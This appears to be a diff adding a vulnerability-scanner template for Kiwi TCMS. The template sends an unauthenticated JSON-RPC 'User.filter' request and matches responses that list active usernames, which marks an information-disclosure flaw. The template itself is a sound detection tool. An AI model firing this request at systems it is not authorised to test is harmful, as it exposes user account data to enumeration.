@@ -1,0 +1,37 @@
+id: kiwitcms-json-rpc
+info:
+  name: Kiwi TCMS Information Disclosure
+  severity: high
+  tags:
+  - kiwitcms
+  - exposure
+  - misconfig
+  - hackerone
+  - vuln
+requests:
+- raw:
+  - 'POST /json-rpc/ HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/json
+
+    Accept-Encoding: gzip, deflate
+
+
+    {"jsonrpc":"2.0","method":"User.filter","id": 1,"params":{"query":{"is_active":true}}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: and
+    words:
+    - result
+    - username
+    - jsonrpc
+    - is_active
